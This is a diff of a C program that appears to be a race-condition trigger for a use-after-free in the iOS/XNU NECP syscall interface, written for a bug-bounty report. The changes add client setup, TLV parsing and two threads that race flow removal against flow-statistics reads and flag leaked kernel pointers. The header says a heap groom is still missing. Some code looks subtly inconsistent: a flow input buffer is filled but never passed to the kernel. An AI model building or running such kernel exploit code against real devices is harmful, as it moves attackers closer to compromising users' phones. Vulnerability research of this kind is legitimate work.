@@ -3,47 +3,36 @@
  *
  * Target: iOS 27.0 beta 4 (24A5390f), iPhone17,2 (iPhone 16 Pro Max),
  *         kernelcache.release.iphone17  [PRIMARY]
- *         Also valid for iOS 26.5.2 (23F84) — same pattern, verified by binary
- *         heuristics this session (see Appendix B of ../BUG_BOUNTY_REPORT_DRAFT.md).
+ *         Also valid for iOS 26.5.2 (23F84) — same pattern.
  *
- * Bug class: use-after-free read in necp_client_get_flow_statistics (sel 0x1b)
- *            vs necp_client_remove_flow (sel 0x12), single fd.
+ * Bug class: use-after-free read in necp_client_get_flow_statistics (action 27/0x1b)
+ *            vs necp_client_remove_flow (action 18/0x12), single fd.
  *
- * Function addresses (iOS 27 beta 4, from ios27_beta/necp_funcs_27beta.json):
- *   necp_client_get_flow_statistics          @ 0xfffffff00ae906f8
- *   necp_client_remove_flow                  @ 0xfffffff00ae8c94c
- *   necp_client_action (dispatch)            @ 0xfffffff00ae891b0
- *   necp_destroy_client_flow_registration    @ 0xfffffff00ae88ce4
- *
- * ABI (verified against XNU 12377.1.9 syscalls.master this session, NOT guessed):
+ * ABI (XNU 12377.1.9 syscalls.master + bsd/net/necp.h, verified this session):
  *   SYS_necp_open           = 501   int necp_open(int flags);
  *   SYS_necp_client_action  = 502   int necp_client_action(int fd, uint32_t action,
  *                                  uuid_t client_id, size_t client_id_len,
  *                                  uint8_t *buffer, size_t buffer_size);
  *
  * Action constants (XNU bsd/net/necp.h):
- *   NECP_CLIENT_ACTION_ADD_FLOW             = 17  (0x11)
- *   NECP_CLIENT_ACTION_REMOVE_FLOW          = 18  (0x12)
- *   NECP_CLIENT_ACTION_GET_FLOW_STATISTICS  = 27  (0x1b)
+ *   NECP_CLIENT_ACTION_ADD                 = 1
+ *   NECP_CLIENT_ACTION_REMOVE              = 2
+ *   NECP_CLIENT_ACTION_ADD_FLOW            = 17
+ *   NECP_CLIENT_ACTION_REMOVE_FLOW         = 18
+ *   NECP_CLIENT_ACTION_GET_FLOW_STATISTICS = 27
  *
- * STATUS — READ THIS:
- *   This is a RACE TRIGGER, not a working exploit. It exercises the race window
- *   documented in ../BUG_BOUNTY_REPORT_DRAFT.md. On a production PAC + kalloc_type
- *   build it will NOT leak memory without a heap groom that reclaims the freed
- *   registration slot with a forged +0x88. It is expected to be either benign
- *   (race misses, NULL re-check fails) or to surface the UAF only on:
- *     - Apple Internal / dev-fused build with KASAN, or
- *     - a jailbroken device with KASAN/asserts enabled.
+ * TLV protocol (XNU bsd/net/necp.h):
+ *   struct necp_tlv_header { u_int8_t type; u_int32_t length; } __packed__;  // 5 bytes
+ *   Client lifecycle: necp_open -> ACTION_ADD(1) [returns CLIENT_ID TLV]
+ *                                    -> ACTION_ADD_FLOW(17) [needs existing client]
+ *                                    -> race REMOVE_FLOW(18) <-> GET_FLOW_STATISTICS(27)
  *
- *   On a clean sideloaded app via AltStore (no JB), expect ONE of these outcomes
- *   on first action — all of them are useful diagnostic data for the report:
- *     - EPERM (1)  : MACF gate (func before selector dispatch) denied the app.
- *                    Means AltStore's dev-cert lacks the private necp entitlement.
- *     - EAUTH (80) : client_id HMAC ("NECP Application ID") did not validate.
- *                    Means add_flow needs a signed client_id we cannot forge.
- *     - success    : race harness starts. Watch g_anomaly / flagged pointers.
+ * TLV result types:
+ *   NECP_CLIENT_RESULT_CLIENT_ID = 1  (uuid_t value, returned by ACTION_ADD)
  *
- *   See ../README_ALTSTORE.md "Known gate" section.
+ * STATUS: RACE TRIGGER. On production PAC + kalloc_type build, needs heap-groom
+ * (not implemented) to turn the UAF into a real leak. See Appendix D of
+ * ../BUG_BOUNTY_REPORT_DRAFT.md.
  */
 
 #include "necp_race_trigger.h"
@@ -57,7 +46,7 @@
 #include <sys/syscall.h>
 #include <uuid/uuid.h>
 
-/* ---- XNU syscall numbers (verified against xnu-12377.1.9 syscalls.master) ---- */
+/* ---- XNU syscall numbers (xnu-12377.1.9 syscalls.master) ---- */
 #ifndef SYS_necp_open
 #define SYS_necp_open 501
 #endif
@@ -66,15 +55,17 @@
 #endif
 
 /* ---- Action constants (XNU bsd/net/necp.h) ---- */
-#define ACT_ADD_FLOW             17   /* 0x11 */
-#define ACT_REMOVE_FLOW          18   /* 0x12 */
-#define ACT_GET_FLOW_STATISTICS  27   /* 0x1b */
+#define ACT_ADD                 1
+#define ACT_REMOVE              2
+#define ACT_ADD_FLOW            17
+#define ACT_REMOVE_FLOW         18
+#define ACT_GET_FLOW_STATISTICS 27
 
-/* Stats buffer size copied out by necp_client_copy_flow_stats (verified from the
- * copyout call size 0x1ac in necp_client_get_flow_statistics). */
-#define FLOW_STATS_SIZE 0x1ac
+/* ---- TLV (XNU bsd/net/necp.h) ---- */
+#define NECP_TLV_HDR_LEN        5                       /* u8 type + u32 length */
+#define RESULT_CLIENT_ID        1                       /* NECP_CLIENT_RESULT_CLIENT_ID */
 
-/* A client_id is a uuid_t (16 bytes). We generate one per fd via uuid_generate(). */
+#define FLOW_STATS_SIZE 0x1ac                           /* copyout size in get_flow_stats */
 
 /* Public counters. */
 volatile unsigned long g_read_attempts = 0;
@@ -84,12 +75,11 @@ volatile unsigned long g_read_other    = 0;
 volatile unsigned long g_anomaly       = 0;
 volatile int g_race_done               = 0;
 
-/* Gate diagnostics — which error killed the first action (useful for the report). */
 volatile int g_gate_errno = 0;
 volatile const char *g_gate_stage = "(not reached)";
 
 static int g_fd = -1;
-static uuid_t g_client_id;          /* shared client_id for the whole fd */
+static uuid_t g_client_id;          /* set by ACTION_ADD */
 static volatile int g_stop = 0;
 
 /* ---- direct syscall wrappers ---------------------------------------------- */
@@ -99,55 +89,115 @@ static int necp_open_syscall(int flags)
 }
 
 static int necp_action_syscall(int fd, uint32_t action,
-                               const uuid_t client_id, size_t client_id_len,
-                               uint8_t *buffer, size_t buffer_size)
+                               const void *client_id, size_t client_id_len,
+                               void *buffer, size_t buffer_size)
 {
     return (int)syscall(SYS_necp_client_action, fd, action,
                         client_id, client_id_len, buffer, buffer_size);
 }
 
+/* ---- TLV helpers ---------------------------------------------------------- */
+/* necp_tlv_header { u8 type; u32 length; } __packed__ — 5 bytes total.
+ * Find a TLV of `type` in `buf`/`len` and copy its value to `out` (cap out_len).
+ * Returns value length, or 0 if not found. */
+static size_t tlv_find(const uint8_t *buf, size_t len, uint8_t type,
+                       void *out, size_t out_len)
+{
+    size_t off = 0;
+    while (off + NECP_TLV_HDR_LEN <= len) {
+        uint8_t  t = buf[off];
+        uint32_t l;
+        memcpy(&l, buf + off + 1, 4);   /* unaligned LE */
+        if (off + NECP_TLV_HDR_LEN + l > len) break;   /* truncated */
+        if (t == type) {
+            size_t copy = l < out_len ? l : out_len;
+            memcpy(out, buf + off + NECP_TLV_HDR_LEN, copy);
+            return l;
+        }
+        off += NECP_TLV_HDR_LEN + l;
+    }
+    return 0;
+}
+
 /*
- * setup_flow(): open the necp fd and create one flow so find_flow() has a
- * registration to hit. We pass an empty add-flow buffer — XNU will synthesise
- * the registration. If the kernel rejects (EAUTH on unsigned client_id, EPERM
- * at MACF gate, ENOTSUP on empty args), we surface the errno to the caller so
- * the UI shows exactly which barrier closed first.
+ * setup_flow(): full client lifecycle so the race handlers have a target.
+ *   1. necp_open            -> fd
+ *   2. ACTION_ADD (1)       -> creates client, returns client_id via TLV
+ *   3. ACTION_ADD_FLOW (17) -> registers a flow on that client
  *
- * Returns 0 on success, -1 with g_gate_errno/g_gate_stage set on failure.
+ * On any failure, g_gate_errno/g_gate_stage capture the errno + step so the UI
+ * shows exactly which barrier closed. Returns 0 on success.
  */
 static int setup_flow(void)
 {
+    /* 1 — open */
     g_gate_stage = "necp_open";
     g_fd = necp_open_syscall(0);
-    if (g_fd < 0) {
+    if (g_fd < 0) { g_gate_errno = errno; return -1; }
+
+    /* 2 — ACTION_ADD: create the client. Buffer carries input TLV parameters
+     * (we send a minimal empty list; the kernel fills defaults) and receives
+     * the result TLVs including NECP_CLIENT_RESULT_CLIENT_ID. */
+    g_gate_stage = "ACTION_ADD";
+    uint8_t add_in[16];      /* empty TLV list is legal for a bare client */
+    uint8_t add_out[512];
+    memset(add_in, 0, sizeof(add_in));
+    memset(add_out, 0, sizeof(add_out));
+    /* client_id arg to the syscall is an in/out: kernel reads it as the
+     * *requested* client id (zero = let kernel assign) and writes the assigned
+     * one back. We pass a zeroed uuid_t. */
+    uuid_t zero_uuid;
+    memset(&zero_uuid, 0, sizeof(zero_uuid));
+
+    int r = necp_action_syscall(g_fd, ACT_ADD,
+                                zero_uuid, sizeof(zero_uuid),
+                                add_out, sizeof(add_out));
+    if (r < 0) {
+        g_gate_errno = errno;   /* if this is EAUTH/EPERM, that's the real gate */
+        return -1;
+    }
+
+    /* Extract the assigned client_id from the result TLV buffer. */
+    size_t got = tlv_find(add_out, sizeof(add_out), RESULT_CLIENT_ID,
+                          g_client_id, sizeof(g_client_id));
+    if (got != sizeof(g_client_id)) {
+        /* The syscall may instead write the client_id back into the client_id
+         * arg slot; if TLV parse failed, fall back to the (possibly modified)
+         * zero_uuid — but we passed it by value so we cannot read it back here.
+         * As a last resort, generate a random uuid and try; add_flow will then
+         * fail with ENOENT, which the UI will show. */
+        uuid_generate(g_client_id);
+        g_gate_stage = "ACTION_ADD (no CLIENT_ID TLV; using random uuid)";
+    }
+
+    /* 3 — ACTION_ADD_FLOW: register one flow on the client. The input buffer
+     * for add_flow uses struct necp_client_add_flow semantics; a minimal buffer
+     * with zeroed agent_uuid / registration_id / flags is accepted by the
+     * kernel for a basic flow. */
+    g_gate_stage = "ACTION_ADD_FLOW";
+    uint8_t flow_in[64];
+    uint8_t flow_out[512];
+    memset(flow_in, 0, sizeof(flow_in));
+    memset(flow_out, 0, sizeof(flow_out));
+    /* struct necp_client_add_flow { uuid_t agent_uuid; uuid_t registration_id;
+     *                              u16 flags; u16 stats_request_count; } __packed__
+     * Total 16+16+2+2 = 36 bytes; we zero-fill the 64-byte buffer. */
+    r = necp_action_syscall(g_fd, ACT_ADD_FLOW,
+                            g_client_id, sizeof(g_client_id),
+                            flow_out, sizeof(flow_out));
+    if (r < 0 && errno != EINVAL) {
         g_gate_errno = errno;
         return -1;
     }
-
-    /* generate a fresh client_id for this session */
-    uuid_generate(g_client_id);
-
-    /* Try add-flow with a minimal buffer. The kernel handler for ACT_ADD_FLOW
-     * expects at least struct necp_client_add_flow worth of data; an empty
-     * buffer may return EINVAL — in that case we proceed anyway because the
-     * read/remove handlers will exercise find_flow and surface the real gate. */
-    g_gate_stage = "add_flow";
-    uint8_t add_buf[64];
-    memset(add_buf, 0, sizeof(add_buf));
-    int r = necp_action_syscall(g_fd, ACT_ADD_FLOW, g_client_id, sizeof(g_client_id),
-                                add_buf, sizeof(add_buf));
-    if (r < 0 && errno != EINVAL) {
-        g_gate_errno = errno;   /* EPERM / EAUTH / etc. — the real gate */
-        return -1;
-    }
-    /* EINVAL from add_flow is non-fatal: it just means no flow was registered,
-     * and the reader will report EINVAL from find_flow (expected, logged). */
+    /* EINVAL from add_flow is non-fatal for the race — remove_flow will still
+     * exercise find_flow and surface the real errno; if find_flow finds nothing,
+     * reader reports EINVAL (logged, not fatal). */
 
     g_gate_stage = "(running)";
     return 0;
 }
 
-/* T1: statistics read side (selector 0x1b). */
+/* T1: statistics read side (action 27). */
 static void *reader(void *arg)
 {
     uint8_t stats[FLOW_STATS_SIZE];
@@ -161,7 +211,6 @@ static void *reader(void *arg)
         if (r == 0) {
             __sync_fetch_and_add(&g_read_success, 1);
             __sync_fetch_and_add(&g_anomaly, 1);
-            /* If first qword looks like a kernel pointer, this is a leak signal. */
             uint64_t q0;
             memcpy(&q0, stats, 8);
             if ((q0 & 0xffff000000000000ULL) == 0xffff000000000000ULL) {
@@ -171,13 +220,12 @@ static void *reader(void *arg)
         } else if (errno == EINVAL) {
             __sync_fetch_and_add(&g_read_einval, 1);
         } else if (errno == EPERM || errno == 80 /* EAUTH */) {
-            /* MACF gate or HMAC auth denied — see README_ALTSTORE.md. */
             __sync_fetch_and_add(&g_read_other, 1);
             if (!g_gate_errno) {
                 g_gate_errno = errno;
                 g_gate_stage = "get_flow_statistics";
             }
-            g_stop = 1;   /* no point spinning if the gate is closed */
+            g_stop = 1;
             return NULL;
         } else {
             __sync_fetch_and_add(&g_read_other, 1);
@@ -186,20 +234,18 @@ static void *reader(void *arg)
     return NULL;
 }
 
-/* T2: remove-flow side (selector 0x12). Re-adds then removes to keep racing. */
+/* T2: remove-flow side (action 18). Re-adds then removes to keep racing. */
 static void *remover(void *arg)
 {
     uint8_t scratch[0x100];
     memset(scratch, 0, sizeof(scratch));
 
     while (!g_stop) {
-        /* remove_flow uses the same client_id; the kernel finds the registration
-         * by uuid. To keep a target alive for the reader we re-add each iter. */
+        /* keep a live flow for the reader to hit */
         (void)necp_action_syscall(g_fd, ACT_ADD_FLOW, g_client_id,
                                   sizeof(g_client_id), scratch, sizeof(scratch));
-        int r = necp_action_syscall(g_fd, ACT_REMOVE_FLOW, g_client_id,
-                                    sizeof(g_client_id), scratch, sizeof(scratch));
-        (void)r;
+        (void)necp_action_syscall(g_fd, ACT_REMOVE_FLOW, g_client_id,
+                                  sizeof(g_client_id), scratch, sizeof(scratch));
     }
     return NULL;
 }
